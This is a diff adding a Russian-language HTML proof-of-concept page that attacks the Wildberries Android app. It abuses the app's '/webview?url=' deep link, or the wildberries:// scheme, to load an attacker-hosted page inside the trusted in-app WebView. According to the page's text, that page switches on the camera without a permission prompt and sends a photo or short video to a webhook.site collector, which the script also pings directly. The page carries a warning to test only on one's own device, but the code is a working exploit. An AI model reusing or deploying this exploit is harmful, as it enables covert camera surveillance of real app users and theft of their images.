@@ -1,0 +1,42 @@
+<!doctype html>
+<!-- PoC demo page v1 -->
+<html lang="ru"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Тест уязвимости — Wildberries Android</title>
+<style>
+  body{font-family:system-ui,sans-serif;margin:20px;max-width:640px;font-size:16px;line-height:1.45;color:#222}
+  h1{font-size:21px;margin:0 0 10px}
+  button{display:block;width:100%;margin:10px 0;padding:16px;font-size:17px;border:0;border-radius:12px;background:#cb11ab;color:#fff}
+  button.secondary{background:#555}
+  .s{font-size:13px;color:#666}
+  pre{white-space:pre-wrap;background:#f4f4f4;padding:10px;font-size:12px;border-radius:8px}
+</style></head>
+<body>
+<h1>Тест: сторонняя страница + камера внутри приложения Wildberries (Android)</h1>
+<p>Откройте эту страницу на телефоне, где установлено приложение Wildberries, и нажмите кнопку.
+Приложение откроет стороннюю страницу в своём встроенном браузере, камера включится <b>без запроса разрешения</b>,
+и снятое уйдёт на хост теста. Тестировать только на своём устройстве.</p>
+
+<button id="b1">Проверить: один снимок с фронтальной камеры</button>
+<button id="b2" class="secondary">Проверить: видео 5 секунд</button>
+<p class="s">Если ссылка открывается в браузере, а не в приложении — <a id="alt" href="#">вариант через схему wildberries://</a></p>
+<pre id="o">Готово к проверке.</pre>
+
+<script>
+// The attacker's page that runs inside the Wildberries WebView, and the collector that receives the capture.
+const PAGE = "https://mishakfkf-rgb.github.io/wb-webview-poc/v5.html";
+const API = "https://webhook.site/8f8ef814-9aad-4d3b-8ad7-d841cae52c8a";
+
+function go(kind, viaScheme) {
+  // The vulnerable entry: the app link "/webview?url=..." takes any address and opens it in the trusted in-app WebView.
+  const payload = PAGE + "?" + (kind === "photo" ? "shot=1&" : "") + "api=" + encodeURIComponent(API);
+  const entry = (viaScheme ? "wildberries://webview?url=" : "https://www.wildberries.ru/webview?url=")
+              + encodeURIComponent(payload) + "&title=" + encodeURIComponent("Безопасность");
+  document.getElementById("o").textContent = "Открываю ссылку:\n" + entry;
+  try { fetch(API + "?ev=demo-click&kind=" + kind); } catch (e) {}
+  location.href = entry;
+}
+document.getElementById("b1").onclick = () => go("photo", false);
+document.getElementById("b2").onclick = () => go("video", false);
+document.getElementById("alt").onclick = (e) => { e.preventDefault(); go("photo", true); };
+</script>
+</body></html>
